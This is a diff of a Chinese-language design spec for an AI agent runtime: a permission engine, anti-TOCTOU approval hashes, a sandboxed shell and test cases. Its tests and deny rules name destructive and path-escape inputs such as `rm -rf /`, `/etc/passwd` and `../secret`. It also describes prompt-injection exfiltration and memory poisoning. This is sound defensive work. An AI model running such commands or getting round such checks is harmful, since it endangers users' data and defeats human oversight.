+// ✅ 正确：先显式扫描全作用域是否存在 deny（存在即拒绝，短路返回）→ 再用 override 链区分 ask / allow；override 与 fallback 严格分离 + payload_hash & policy_version 双校验
+const allLayers = [managed, defaults, agent, session];
+if (allLayers.some(layer => layer.some(r => r.action === "deny" && matchRule(r, toolName, canonicalResource)))) {
+  return { decision: "deny", reason: "explicit_deny_matched" };
+}
+const base = evaluateOverrideChain(allLayers, toolName, canonicalResource); // 仅在无 deny 时区分 ask / allow
+const effective = base === "ask" ? (matchSaved(savedApprovals, toolName, canonicalResource) ?? "ask") : base;
 if (effective === "ask") {
-  const ticket = approvalStore.consume(sessionId, toolName, payloadHash, currentPolicyVersion);
-  if (!ticket) return { effect: "ask", payloadHash, policyVersion: currentPolicyVersion };
+  const ticket = approvalStore.consume(session_id, toolName, payload_hash, policy_version);
+  if (!ticket) return { decision: "ask", reason: "policy_requires_approval", payload_hash, policy_version };
 }
 ```
 
@@ -2082,19 +2238,19 @@ await waitForStdoutEOF(child.stdout);  // 若孙进程继承 FD，此处永久�
    1. Token 由 SecretBroker 在代理/执行边界注入，LLM 全程零接触，输出自动脱敏；
    2. 读取外部不可信网页/issue 后会话自动置 taint.add("saw_untrusted")；
    3. 读私有文件/代码后置 taint.add("read_private")；
-   4. 调用外发工具时 PermissionGuard 检测到双污点，强制降级为 ask（附完整 payloadHash 人工审阅）或交给无私密权限的隔离分析子 Agent。
+   4. 调用外发工具时 PermissionGuard 先确认无显式 deny，再检测到双污点并强制升级为 ask（附完整 payload_hash 人工审阅；无人值守时直接 deny）或交给无私密权限的隔离分析子 Agent。
 ```
 
 ---
 
 ## 5. 分步施工指南
 
-1. **定义工具与权限契约**：按 [`../assets/tool-def.schema.json`](../assets/tool-def.schema.json) 和 [`../assets/permission-rule.schema.json`](../assets/permission-rule.schema.json) 创建 `ToolDef`、`PermissionRule`、`ApprovalRecord`、`TaintFlag` 类型及 Canonical JSON / SHA-256 工具函数。
+1. **定义工具与权限契约**：按 [`../assets/tool-def.schema.json`](../assets/tool-def.schema.json) 和 [`../assets/permission-rule.schema.json`](../assets/permission-rule.schema.json) 创建 `ToolDef`、`PermissionRule`、`ApprovalBinding`、`Constraint`、`PermissionDecision`、`TaintFlag` 类型及 Canonical JSON / SHA-256 工具函数。
 2. **实现 `resolve_safe_path` 与 `FileMutationQueue`**：覆盖已存在路径 `realpath`、未创建文件最近祖先回溯、OS 大小写感知、末尾分隔符边界保护及按规范键的串行写锁。
 3. **实现最小文件与搜索原语**：`read_file`（`head` 截断）、`write_file`（原子写）、`edit_file`（4 级归一化 + 原始行尾/BOM 保留 + `missHint`）、`glob`、`grep`、`read_artifact`。每工具附带正反相邻选择描述。
 4. **实现 `execute_shell_sandboxed`**：接入 `SandboxDriver` 接口（提供容器 / Seatbelt / bwrap 实现及显式标注 `none_dev_only` 的开发 stub），实现 PGID 进程组清理、`2s` 管道排空宽限、头尾截断落盘与 `SecretBroker` 脱敏。
-5. **实现双层权限引擎 `PermissionGuard`**：实现 `override`（`managed → default → agent → session`）+ `fallback`（`saved_approvals` 仅结算 `ask`）+ 偏序格合并 `deny > ask > allow` + `explicit_only` 保护 + `plan_readonly` 拦截 + `unattended` 兜底 + 致命三要素污点守卫。
-6. **实现防 TOCTOU 审批核销与并发调度**：将审批记录持久化至存储层，核销时强制比对 `payloadHash` 与 `policyVersion`；在工具执行器接入参数级并发安全分组，完成统一执行管道（查找 → 校验 → 权限 → `before_tool` → 写前状态 → 沙箱执行 → 截断脱敏落盘 → `after_tool`）。
+5. **实现双层权限引擎 `PermissionGuard`**：严格按 `deny > ask > allow` 顺序执行——先检查不可覆盖硬拒绝（路径逃逸、受保护路径、`plan_readonly`、系统不变量）→ 全作用域显式 `deny`（`managed/policy` 优先，再 `default → agent → session`，以及无人值守下的致命三要素）→ 再检查 `ask` 触发条件（非无人值守致命三要素、`explicit_only` 未获点名授权、策略/默认 `ask`；`saved_approval` 仅结算普通 `ask`）→ 最后才 `allow`，兜底失败关闭。
+6. **实现防 TOCTOU 审批核销与并发调度**：将审批记录（`ApprovalBinding`）持久化至存储层，核销时强制比对 `payload_hash` 与 `policy_version`；在工具执行器接入参数级并发安全分组，完成统一执行管道（查找 → 校验 → 权限 → `before_tool` → 写前状态 → 沙箱执行 → 截断脱敏落盘 → `after_tool`）。
 7. **运行反向安全测试与全套门禁**：故意构造违规调用，验证每条防护都能准确报错拦截，结果记入项目进度文档。
 
 ---
@@ -2105,14 +2261,16 @@ await waitForStdoutEOF(child.stdout);  // 若孙进程继承 FD，此处永久�
 
 - [ ] **工具数量与 Schema 校验**：默认核心工具数 ≤ 20（编码推荐 4–12）；未知工具、缺参、错类型均返回 `is_error=true` 且不抛未捕获异常。
 - [ ] **持久化 `allow` 不覆盖 `deny`**：`managed/default` 含 `deny shell("rm *")`，`saved_approvals` 含 `allow shell("*")` → 裁决结果**必须**为 `deny`，实际执行次数为 **0**。
+- [ ] **低层 `deny` 不被高层/后续 `allow` 覆盖**：`default` 层存在匹配的 `deny` 规则、`session` 层随后存在匹配的 `allow` 规则（无论 `priority` 高低或规则顺序先后）→ 裁决结果**必须**为 `deny`（存在即拒绝），实际执行次数为 **0**。
 - [ ] **显式授权动作保护**：规则含 `"*" -> allow`（无点名 `external_send`）→ 调用 `external_send` 仍返回 `ask`（无人值守时为 `deny`）。
 - [ ] **Plan 模式零工具变动拦截**：切 `plan_readonly` 后序列化的 `tools[]` 字节完全不变，调用 `write_file` / `edit_file` 被拦截且磁盘文件未改变。
-- [ ] **防 TOCTOU 审批失效**：针对参数 A 生成审批票据后，将参数改为 B 或将 `policyVersion + 1` → 核销**必须失败**并重新触发 `ask`。
+- [ ] **防 TOCTOU 审批失效**：针对参数 A 生成审批票据（`ApprovalBinding`）后，将参数改为 B 或将 `policy_version + 1` → 核销**必须失败**并重新触发 `ask`。
 - [ ] **路径逃逸与大小写绕过阻断**：测试 `../secret`、绝对路径 `/etc/passwd`、工作区内指向工作区外的符号链接、以及大小写变体 `.ENV`（在大小写不敏感模式）→ 全部被 `deny` 且返回 `path_escape`。
 - [ ] **同文件写锁与 Unicode 归一化编辑**：并发对同一文件发起 2 次 `edit_file`（一次含弯引号/CRLF 差异）→ 无丢失更新，未修改区域保留原始行尾与 BOM。
 - [ ] **PGID 彻底清理与管道排空**：运行一个在后台启动 `sleep 60` 孙进程并继承 stdout 的命令，设超时 `500ms` → `3.5s` 内命令必须返回 `timed_out=true`，且 `kill -0 <grandchild_pid>` 确认孙进程已彻底消亡。
 - [ ] **致命三要素阻断与 Secret 脱敏**：模拟会话读取私有文件 + 不可信网页后尝试调用 `external_send` → 代码层阻断（执行次数 0）；让 Shell 打印环境变量中的假密钥 → 工具返回与日志中仅出现 `[REDACTED:...]`，原密钥字符串出现次数为 **0**。
-- [ ] **反向验证**：临时关闭 `fallback` 隔离或 `realpath` 校验，确认对应安全测试确实转为 FAIL（证明测试本身有效，而不是永远恒绿）。
+- [ ] **致命三要素 + 策略级 `deny` 组合回归测试**：当某外发操作**同时**触发致命三要素（`read_private` + `saw_untrusted` + `risk_level: "external"`）**且**命中策略级 `deny`（`scope: "policy", source: "managed", action: "deny"`）→ 引擎**必须返回 `decision: "deny"`，绝不能返回 `ask`**；并断言实际执行次数为 **0**、**未弹出任何审批请求**。
+- [ ] **反向验证**：临时关闭 `fallback` 隔离或 `realpath` 校验，或把致命三要素 `ask` 检查移到策略级 `deny` 之前，确认对应安全测试确实转为 FAIL（证明测试本身有效，而不是永远恒绿）。
 
 ---
 
@@ -2124,7 +2282,7 @@ await waitForStdoutEOF(child.stdout);  // 若孙进程继承 FD，此处永久�
 | “把用户点过 Allow always 的规则直接追加到策略列表末尾最快。” | 这是致命安全漏洞：一条 `allow *` 会覆盖之前的 `deny rm -rf *`。**必须**严格区分 `override` 层与只结算 `ask` 的 `fallback` 层。 |
 | “只检查路径里有没有 `..` 就够防目录遍历了。” | 绝对路径、URL 编码、符号链接和大小写变体都能轻易绕过 `includes("..")`。**必须**使用 `realpath`（新文件回溯最近存在祖先）+ 末尾分隔符前缀包含检查。 |
 | “Shell 超时后直接 `child.kill()` 就行，不用管进程组。” | 孙进程会成为孤儿并持续占用 stdout 导致 Agent 死锁挂起。**必须**创建独立 PGID / Job Object，按 `SIGTERM → 1s → SIGKILL → 2s 管道排空强关` 清理。 |
-| “用户已经批准过这个工具名，不用再算参数哈希。” | 批准 `shell` 执行 `ls` 不等于批准执行 `rm -rf /`。**必须**绑定 `SHA-256(canonicalArgs + resolvedResources)` 与 `policyVersion` 防 TOCTOU。 |
+| “用户已经批准过这个工具名，不用再算参数哈希。” | 批准 `shell` 执行 `ls` 不等于批准执行 `rm -rf /`。**必须**绑定 `SHA-256(canonical_args + resolved_resources + policy_version)` 的 `ApprovalBinding` 防 TOCTOU。 |
 | “本地开发阶段先把沙箱和脱敏留空，上线前再补。” | 留空会导致后续测试与业务默认依赖无隔离行为。必须先定义完整 `SandboxDriver` 与 `SecretBroker` 接口并接入脱敏与默认拒绝规则，生产部署严禁 `none_dev_only`。 |
 
 ---
@@ -2210,7 +2368,7 @@ await waitForStdoutEOF(child.stdout);  // 若孙进程继承 FD，此处永久�
 | **显式缓存断点协议（Cache Breakpoint）** | `explicit_breakpoint` | 完整启用显式断点（上限 `4`），按“工具末尾 → 系统首尾 → 消息尾部”顺序放置。 |
 | **自动前缀缓存协议（Automatic Prefix Caching）** | `automatic_prefix` | 服务端自动按前缀匹配缓存，**跳过显式断点注入**。 |
 | **仅支持系统提示与消息断点的缓存协议** | `system_and_message_breakpoint` | 忽略工具定义上的断点，仅启用 `targets: ["system", "messages"]`。 |
-| **仅使用最后一个断点的缓存协议** | `last_breakpoint_only` | 只认请求里的最后一个断点。如果在消息尾部自动打点，每轮对话都会让该断点位置变化，导致重写整段缓存反而更贵，因此**禁止尾部自动打点**（`cacheTailEnabled: false`）。 |
+| **仅使用最后一个断点的缓存协议** | `last_breakpoint_only` | 只认请求里的最后一个断点。如果在消息尾部自动打点，每轮对话都会让该断点位置变化，导致重写整段缓存反而更贵，因此**禁止尾部自动打点**（`cache_tail_enabled: false`，对齐 `run-config.schema.json` 的 `kv_cache.cache_tail_enabled`）。 |
 
 此外，一次性辅助请求（如压缩摘要或分支摘要）必须强制设置 `cacheRetention: "none"`（除非明确复用原前缀做原地压缩，见 [03 上下文与压缩](./03-context-and-compaction.md)），防止白白支付高额缓存写入费用。
 
@@ -2283,7 +2441,7 @@ export interface ModelCapabilities {
   promptCacheMode: PromptCacheMode;
   maxCacheBreakpoints: number;        // 显式断点模式下默认 4
   cacheTargets: Array<"tools" | "system" | "messages">;
-  cacheTailEnabled: boolean;          // last_breakpoint_only 协议必须设为 false
+  cache_tail_enabled: boolean;        // 对齐 run-config.schema.json kv_cache.cache_tail_enabled；last_breakpoint_only 协议必须设为 false
   vision: boolean;
   pdfInput: boolean;
   audioInput: boolean;
@@ -2359,7 +2517,7 @@ function inject_cache_breakpoints(req: ModelRequest, caps: ModelCapabilities):
 
   // 按协议族收敛允许的目标与尾部策略
   targets = caps.cacheTargets
-  allow_tail = caps.cacheTailEnabled
+  allow_tail = caps.cache_tail_enabled
   if caps.promptCacheMode == "system_and_message_breakpoint":
     targets = targets.filter(t => t != "tools")      // 该协议忽略工具定义断点
   if caps.promptCacheMode == "last_breakpoint_only":
@@ -2710,6 +2868,7 @@ function classify(err: any) {
 export type MemoryScope = "session" | "user" | "workspace" | "global";
 export type TrustLevel  = "user_verified" | "system_verified" | "agent_inferred" | "untrusted_external";
 
+// 注：MemoryRecord 属记忆子系统自有结构，落盘/传输时映射为 snake_case
 export interface MemoryRecord {
   id: string;                         // "mem_<ulid>"（按时间排序的唯一 ID）
   tenantId: string;
@@ -2749,7 +2908,7 @@ export type MemoryQueryResult =
         │ 通过
         ▼
 [2. 是否低信任 / 污点 / 跨层提升?]
-        ├── 是，且无匹配 payloadHash 的有效审批 ──► 写入草案区 (PendingApproval)，正式查询永不召回
+        ├── 是，且无匹配 payload_hash 的有效审批 ──► 写入草案区 (PendingApproval)，正式查询永不召回
         │
         └── 否（或已获审批）
                 │
@@ -2906,7 +3065,7 @@ export interface KnowledgeRetriever {
          2) 形成跨会话持久化提示词注入投毒。
 ```
 
-**正例**：会话日志与长期记忆物理分离；写入必须经过 Schema 校验 + 密钥扫描；来自 `saw_untrusted` 污点会话或跨层提升的候选一律落入待审草案区，人工批准且绑 `payloadHash` 后才入正式记忆。
+**正例**：会话日志与长期记忆物理分离；写入必须经过 Schema 校验 + 密钥扫描；来自 `saw_untrusted` 污点会话或跨层提升的候选一律落入待审草案区，人工批准且绑 `payload_hash` 后才入正式记忆。
 
 ### 反例 2：单时间轴覆盖删除，丢失历史真相且残留脏摘要
 
@@ -3100,9 +3259,9 @@ export interface TestHarness {
 - `assertToolPairsIntact(messages)`：验证每个 `assistant` 的 `tool_call.id` 都有且仅有 1 条对应的 `tool_result`（无孤儿、无重复），且 `tool_result` 紧随发起它的 `assistant` 消息之后（允许中间夹多条同批 `tool_result`）。
 - `assertValidRun(result)`：若测试夹具自身抛 `HarnessSetupError` / `AssertionTimeoutError`，标记为 `INVALID_HARNESS`，**不得**记为普通断言通过或内核业务失败。
 
-### 3.2 十七项核心不变量精确测试用例规格（T01–T17）
+### 3.2 十七项核心不变量精确测试用例规格（T01–T17，含 T16 组合回归）
 
-每条用例严格给出：**前置条件 / 输入 / Mock 响应序列 / 精确断言**。默认 `RunConfig`（除用例显式覆盖外）：`max_turns=20`、`max_verify_retries=3`、`context_limit_tokens=16000`、`reserve_tokens=4000`、`keep_recent_tokens=2000`、`max_tool_output_chars=8000`、`loop_detection={ soft: 3, hard: 5 }`、`cooperative_stop_ms=5000`。
+每条用例严格给出：**前置条件 / 输入 / Mock 响应序列 / 精确断言**。默认 `RunConfig`（除用例显式覆盖外，对应 [`../assets/run-config.schema.json`](../assets/run-config.schema.json) 的嵌套路径）：`budgets.max_turns=20`、`budgets.max_verify_retries=3`、`compaction.context_window_tokens=16000`、`compaction.reserve_min_tokens=4000`、`compaction.keep_recent_tokens=2000`、`sandbox.max_output_bytes=8000`、`loop_detection={ soft_threshold: 3, hard_threshold: 5, max_consecutive_tool_errors: 5 }`、`streaming.cooperative_stop_ms=5000`。
 
 ---
 
@@ -3121,7 +3280,7 @@ export interface TestHarness {
 
 #### T02. KV-Cache 前缀字节稳定（含时间、文件变化、Plan 切换、动态工具差分）
 
-- **前置条件**：注册 `read_file`（`read`）、`write_file`（`write`）、`get_time`（`read`）；初始模式 `normal`。
+- **前置条件**：注册 `read_file`（`read_only`）、`write_file`（`mutating`）、`get_time`（`read_only`）；初始模式 `normal`。
 - **输入**：第 1 轮后将 `clock.advance(3_600_000)`（虚拟时钟推进 1 小时）、修改工作区文件触发变更通知、切换会话模式为 `plan_readonly`、并触发一次动态 MCP 工具 `mcp_foo` 加载。
 - **Mock 序列**：
   1. `response`: 调 `get_time({})` (`c1`)
@@ -3247,8 +3406,10 @@ export interface TestHarness {
 #### T12. 双层权限持久化 `allow` 不覆盖显式 `deny` + 跨平台路径防护
 
 - **前置条件**：
-  - `base`（`override` 层）：`defaults=[{ "*", "*", "ask" }]`，`agent=[{ "shell", "rm *", "deny" }, { "read", ".config/key", "deny" }]`。
-  - `saved_approvals`（`fallback` 层）：`[{ "shell", "*", "allow" }, { "*", "*", "allow" }]`。
+  - `base`（`override` 层，按 `permission-rule.schema.json` 字段）：
+    - `default`: `[{ id: "d1", scope: "policy", source: "default", tool_pattern: "*", action: "ask", priority: 10, policy_version: 1 }]`
+    - `agent`: `[{ id: "a1", scope: "policy", source: "agent", tool_pattern: "shell", constraints: { resource_pattern: "rm *" }, action: "deny", priority: 100, policy_version: 1 }, { id: "a2", scope: "policy", source: "agent", tool_pattern: "read_file", constraints: { resource_pattern: ".config/key" }, action: "deny", priority: 100, policy_version: 1 }]`
+  - `saved_approvals`（`fallback` 层）：`[{ id: "s1", scope: "persistent", source: "saved_approval", tool_pattern: "shell", constraints: { resource_pattern: "*" }, action: "allow", priority: 50, policy_version: 1 }, { id: "s2", scope: "persistent", source: "saved_approval", tool_pattern: "*", constraints: { resource_pattern: "*" }, action: "allow", priority: 50, policy_version: 1 }]`。
   - `explicit_only_actions = ["artifact_publish"]`（这类动作必须每次由用户亲手点同意，不能靠宽泛“全部允许”放行）；平台设为大小写不敏感（模拟 macOS/Windows）。
 - **Mock 序列**：依次请求 4 个调用：
   1. `shell({ cmd: "rm -rf tmp" })`
@@ -3314,10 +3475,12 @@ export interface TestHarness {
   - 断言：返回 `status == "failed"` 且 `reason == "verification_failed"`（**不得**误报 `budget_exceeded`）。
 - **子用例 C（`last_step` 软着陆）**：`max_turns=2`，Mock 在轮 1、轮 2 均返回工具调用。
   - 断言：第 2 轮（最后一步）发出的请求注入了收尾提示且禁用除 `ends_turn`（执行完即结束当前轮的工具）外的工具，返回可读交接摘要而非未捕获异常。
+- **子用例 D（致命三要素 + 策略级 `deny` 组合回归）**：前置新增策略级拒绝规则 `{ id: "p_deny_mail", scope: "policy", source: "managed", action: "deny", tool_pattern: "send_email", priority: 1000, immutable: true, policy_version: 1 }`；会话处于非无人值守模式（`unattended: false`），Mock 依次调 `read_private` → `fetch_web` → `send_email`。
+  - 断言：当 `send_email` **同时**触发致命三要素且命中策略级 `deny` 时，权限引擎必须返回 **`decision == "deny"`，绝不能返回 `ask`**；`send_email` 实际执行次数为 **0**，且审批存储与前端渠道**没有弹出任何审批请求**（`approval_requests.length == 0`）。
 
 #### T17. 错误分类与重试边界
 
-- **前置条件**：`llm_retry = { maxRetries: 3, baseMs: 1000, capMs: 15000, retryAfterCapMs: 60000 }`。
+- **前置条件**：`retry_policy = { max_retries: 3, base_delay_ms: 1000, max_delay_ms: 15000, retry_after_cap_ms: 60000, timeout_max_retries: 2 }`。
 - **Mock 序列**：分别运行 4 个独立子场景：
   1. `TLS_CERT_ERROR`（证书校验失败）
   2. HTTP `429` 含 `"TPM tokens exceeded"` 与 `Retry-After: 999999`
@@ -3325,7 +3488,7 @@ export interface TestHarness {
   4. HTTP `401`
 - **断言**：
   - 场景 1：实际重试 **0** 次，立刻失败。
-  - 场景 2：分类为 `rate_limit`（**绝不误判为 `context_overflow`**），睡眠等待被 `retryAfterCapMs`（60,000ms，即 `Retry-After` 响应头等待上限）封顶。
+  - 场景 2：分类为 `rate_limit`（**绝不误判为 `context_overflow`**），睡眠等待被 `retry_after_cap_ms`（60,000ms，即 `Retry-After` 响应头等待上限，对齐 `run-config.schema.json` 的 `retry_policy.retry_after_cap_ms`）封顶。
   - 场景 3：不分类为 `auth_error`（仅认 HTTP 401/403 状态码）。
   - 场景 4：分类为 `auth_error`，重试 **0** 次。
 
@@ -3507,6 +3670,7 @@ assertToolPairsIntact(harness.adapter.lastRequest().messages);
 > **注**：A2A（Agent-to-Agent，指智能体之间的标准化任务派发与结果回传协议）。
 
 ```ts
+// 注：以下 3 个编排层结构不属于 5 份内核 Schema；落盘/传输时映射为 snake_case（与 run-config.schema.json 对齐的预算字段已直接使用 snake_case）
 export interface SubagentTaskContract {
   taskId: string;
   parentSessionId: string;
@@ -3520,16 +3684,16 @@ export interface SubagentTaskContract {
     readPaths: string[];
     writePaths: string[];             // explorer/reviewer 必须为空数组 []
     allowNetwork: boolean;            // 涉及私有数据时默认 false
-    maxRiskLevel: "read" | "write";   // 严禁子 Agent 越权获取 destructive/external
+    maxRiskLevel: "read_only" | "mutating"; // 对齐 tool-def.schema.json；严禁子 Agent 越权获取 destructive/external
   };
   acceptanceCriteria: string[];       // 可验证的完成条件
   returnSchema: Record<string, unknown>; // 期望返回的结构化 JSON Schema
   budget: {
-    maxTurns: number;                 // 默认 12–15
-    maxTotalTokens: number;           // 从父预算池中扣减预留
+    max_turns: number;                // 对齐 run-config.schema.json budgets.max_turns；默认 12–15
+    max_total_tokens: number;         // 对齐 run-config.schema.json budgets.max_total_tokens；从父预算池中扣减预留
     timeoutMs: number;
   };
-  depth: number;                      // root=0，每次派生 +1；> maxSubagentDepth 拒绝
+  depth: number;                      // root=0，每次派生 +1；> max_subagent_depth 拒绝
 }
 
 export interface SubagentResultEnvelope {
@@ -3599,7 +3763,7 @@ function allocateChildBudget(parent: BudgetLedger, requestedTokens: number): num
 
 // 2. 防循环互调与递归深度守卫（在 spawn_subagent 入口硬执行）
 function guardSpawn(parent: SessionCtx, req: SubagentTaskContract, config: OrchestrationConfig) {
-  if (req.depth > config.maxSubagentDepth) { // 默认 maxSubagentDepth = 1 或 2
+  if (req.depth > config.max_subagent_depth) { // 对齐 run-config.schema.json budgets.max_subagent_depth，默认 1 或 2
     throw new PolicyError("max_subagent_depth_exceeded");
   }
   if (req.role === "primary") {
@@ -3683,7 +3847,7 @@ function run_parallel_workers(manager, tasks[]):
 | **并发写入** | 3 个 Agent 共享同一目录同时编辑 `src/app.ts` 与 `package.json` | 默认单线程写；确需并行写入时先冻结契约 + 各开独立 Git Worktree + 单整合者逐个合并 |
 | **审查上下文** | 把执行者 40 轮思考和辩解全复制给同一个会话说“请自我审查” | 用全新独立上下文启动只读 Reviewer（[`../assets/reviewer-prompt.md`](../assets/reviewer-prompt.md)），仅给需求、diff 与测试证据 |
 | **结果回收** | 子 Agent 返回 20KB 搜索过程全文塞回父上下文，父循环用 `sleep` 轮询 | 异步返回 `{ sessionID, status: "running" }` + 禁轮询；结束通过 `inbox` 投递精简结构化摘要与 `artifact_ref` |
-| **权限与预算** | 子 Agent 继承最高权限、无深度限制、无预算预留，嵌套爆账单 | `depth <= maxSubagentDepth`、权限单调收窄、父会话硬预留 ≥`25%` 集成预算、同边防循环上限 |
+| **权限与预算** | 子 Agent 继承最高权限、无深度限制、无预算预留，嵌套爆账单 | `depth <= max_subagent_depth`、权限单调收窄、父会话硬预留 ≥`25%` 集成预算、同边防循环上限 |
 | **版本治理** | 用户中途改需求后，旧版本 Worker 迟到结果直接合并覆盖新代码 | 回收时强制核对 `contractVersion` 与 `attempt`，过期回复标 `stale_ignored` 仅入审计 |
 
 ```ts
@@ -4119,8 +4283,8 @@ async function invokeObservingHook(fn: () => Promise<void>, timeoutMs: number, m
 先用大白话把这一节会反复用到的几个词讲清楚：
 - **宿主（Host）**：运行 Agent 主循环、保管权限规则和沙箱的外围内核程序。脚本只能“向宿主申请调工具”，不能自己碰系统资源。
 - **信号量（Semaphore）**：像饭店门口的“8 个号码牌”。并发上限设为 8，就是最多同时允许 8 个子工具在运行，第 9 个必须领号排队，等有人吃完归还再上。
-- **幂等键（`idempotencyKey`）**：给每次业务操作分配的唯一防重编号。即使因为网络抖动或重启问了两次，下游凭同一个编号也只办一次。
-- **审批哈希（`payloadHash`）**：把“工具名 + 规范化参数 + 目标资源 + 策略版本”算出来的一串指纹。用户批准的是这个指纹；真执行前只要改了一个字符，旧审批立刻作废。
+- **幂等键（`idempotency_key`）**：给每次业务操作分配的唯一防重编号。即使因为网络抖动或重启问了两次，下游凭同一个编号也只办一次。
+- **审批哈希（`payload_hash`）**：把“工具名 + 规范化参数 + 目标资源 + 策略版本”算出来的一串指纹。用户批准的是这个指纹；真执行前只要改了一个字符，旧审批立刻作废。
 - **原型逃逸**：脚本顺着语言对象的隐藏继承链（比如 `constructor`、`__proto__`）一路往外爬，企图摸到宿主内部对象或高权限函数。
 - **未捕获异步拒绝（Unhandled Rejection）**：脚本并发发起了一个子调用，但忘了写错误处理（“发出后就不管了”）；如果这个调用后来失败，它就成了无人认领的报错，宿主必须把它兜住并记进诊断信息，不能弄挂进程。
 
@@ -4150,7 +4314,7 @@ async function invokeObservingHook(fn: () => Promise<void>, timeoutMs: number, m
   [5] 领号码牌排队（Semaphore 最多 8 个同时运行；等待期间登记进 queued）
   [6] 执行前复核（拿到名额后再查未取消、未关门，并重算 schemaHash 与权限！）
   [7] before_tool Hook（Fail-closed；改参必重做纯数据 + Schema + 权限复审；若变为 ask 同样暂停审批）
-  [8] Intent-Before-Action（先落盘 tool.intent_recorded + idempotencyKey，同事务转 running）
+  [8] Intent-Before-Action（先落盘 tool.intent_recorded + idempotency_key，同事务转 running）
   [9] 执行实际工具（大附件留宿主存 artifact_ref；返回结果再过纯数据校验，非法算 tool_failed）
   [10] after_tool Hook（异常隔离，禁伪造成功）+ 先脱敏再截断
         │
@@ -4259,26 +4423,27 @@ export interface ToolCatalogSummary {
   hasMore: boolean;                    // 为 true 时必须先调 search 发现签名，严禁猜路径
 }
 
+// 注：本结构会被持久化至副作用账本，其余扩展字段（subCallId、outerCallId、toolPath、errorCode）落盘/传输时映射为 snake_case
 export interface SubCallReceipt {
   subCallId: string;
   outerCallId: string;
   toolPath: string;
-  idempotencyKey: string;
-  sideEffectLevel: "read" | "write" | "external" | "destructive";
+  idempotency_key: string;             // 对齐 ToolPart.idempotency_key
+  side_effect_level: "read_only" | "mutating" | "external" | "destructive"; // 对齐 ToolPart.side_effect_level
   status: "completed" | "error" | "aborted" | "unknown_outcome" | "awaiting_approval";
-  intentEventSeq?: number;
-  artifactRefs?: string[];             // 大文件/二进制留在宿主，只传引用
+  intent_event_seq?: number;           // 对齐 ToolState.running.intent_event_seq
+  artifact_refs?: string[];            // 大文件/二进制留在宿主，只传引用（对齐 compaction_meta.artifact_refs）
   errorCode?: CodeModeErrorCode;
 }
 
 export interface PendingApprovalItem {
-  approvalId: string;
-  subCallId: string;
-  toolPath: string;
-  payloadHash: string;
-  policyVersion: number;
+  approval_id: string;                 // 对应 ApprovalBinding.approval_id
+  sub_call_id: string;
+  tool_path: string;
+  payload_hash: string;                // 对应 ApprovalBinding.payload_hash
+  policy_version: number;              // 对应 ApprovalBinding.policy_version
   reason: string;
-  continuationHint: string;            // 提示模型审批后仅续做剩余步骤，勿重跑已完成写入
+  continuation_hint: string;           // 提示模型审批后仅续做剩余步骤，勿重跑已完成写入
 }
 
 export interface CodeModeResult {
@@ -4293,7 +4458,7 @@ export interface CodeModeResult {
     unhandledRejections: Array<{ code: CodeModeErrorCode; message: string }>;
     abortedQueuedCount: number;        // 被取消的排队中调用数
     abortedInFlightCount: number;      // 被中止的运行中调用数
-    artifactRefs: string[];
+    artifact_refs: string[];
     fullResultArtifactRef?: string;    // 最终信封超 maxOutputBytes 时，完整账本落盘后的引用
     truncatedDueToOutputBudget?: boolean;
   };
@@ -4465,7 +4630,7 @@ function classify_and_redact_error(raw_err, secret_broker) -> { code: CodeModeEr
   stripped = strip_host_stack_traces(raw_err.message)
   redacted = secret_broker.redact(stripped)
   safe_msg = truncate(redacted, 512)
-  retryable = (code == "timeout") and raw_err.side_effect == "read"
+  retryable = (code == "timeout") and raw_err.side_effect == "read_only"
   return { code, message: safe_msg, retryable }
 
 // 统一最终出口闸门：所有返回分支（completed / error / aborted / paused_for_approval）必经此处！
@@ -4491,7 +4656,7 @@ function finalize_result(raw_result, budget, storage, ctx, secret_broker) -> Cod
   // 仅保留最关键的副作用状态摘要（统计数 + 待批概览 + 非只读副作用幂等键摘要）
   summary_counts = count_receipts_by_status(safe_result.completedReceipts)
   compact_pending = (safe_result.pendingApprovals ?? []).slice(0, 5).map(p => ({
-    approvalId: p.approvalId, toolPath: p.toolPath, payloadHash: p.payloadHash, policyVersion: p.policyVersion
+    approval_id: p.approval_id, tool_path: p.tool_path, payload_hash: p.payload_hash, policy_version: p.policy_version
   }))
   compact_error = (safe_result.status == "completed")
     ? { code: "limit_exceeded", message: "final envelope exceeded maxOutputBytes; full ledger stored at " + artifact_ref, retryable: false }
@@ -4508,7 +4673,7 @@ function finalize_result(raw_result, budget, storage, ctx, secret_broker) -> Cod
       unhandledRejections: safe_result.diagnostics.unhandledRejections.slice(0, 3),
       abortedQueuedCount: safe_result.diagnostics.abortedQueuedCount,
       abortedInFlightCount: safe_result.diagnostics.abortedInFlightCount,
-      artifactRefs: safe_result.diagnostics.artifactRefs.slice(0, 5),
+      artifact_refs: safe_result.diagnostics.artifact_refs.slice(0, 5),
       fullResultArtifactRef: artifact_ref,
       truncatedDueToOutputBudget: true
     },
@@ -4520,7 +4685,7 @@ function finalize_result(raw_result, budget, storage, ctx, secret_broker) -> Cod
   if compact_bytes > budget.maxOutputBytes:
     // 极端预算下进一步裁剪可选数组，保底返回状态 + fullResultArtifactRef
     compact.diagnostics.unhandledRejections = []
-    compact.diagnostics.artifactRefs = []
+    compact.diagnostics.artifact_refs = []
     compact.pendingApprovals = undefined
     compact_bytes = utf8_byte_length(canonical_json(compact))
   compact.diagnostics.outputBytes = compact_bytes
@@ -4576,7 +4741,7 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
   in_flight = new Set()                // 正在执行的 task_id
   unhandled_rejections = []
   pending_approvals = []               // 数组：保留并发产生的所有待审批调用，绝不覆盖丢失
-  pending_approval_keys = new Set()    // 按 toolPath + payloadHash 去重
+  pending_approval_keys = new Set()    // 按 tool_path + payload_hash 去重
   aborted_queued_count = 0
   aborted_in_flight_count = 0
 
@@ -4584,20 +4749,20 @@ function execute_code_mode(code, outer_call, ctx, cfg, requested_budget, service
     // 若已被取消/关机/超时/超限抢先中止，不再新建待审批请求
     if abort_kind != null and abort_kind != "paused_for_approval":
       return
-    dedup_key = tool_path + "::" + decision.payloadHash
+    dedup_key = tool_path + "::" + decision.payload_hash
     if dedup_key not in pending_approval_keys:
       pending_approval_keys.add(dedup_key)
       pending_approvals.append({
-        approvalId: create_approval_request(ctx, tool_def, args, decision),
-        subCallId: task_id,
-        toolPath: tool_path,
-        payloadHash: decision.payloadHash,
-        policyVersion: decision.policyVersion,
+        approval_id: create_approval_request(ctx, tool_def, args, decision),
+        sub_call_id: task_id,
+        tool_path: tool_path,
+        payload_hash: decision.payload_hash,
+        policy_version: decision.policy_version,
         reason: decision.reason,
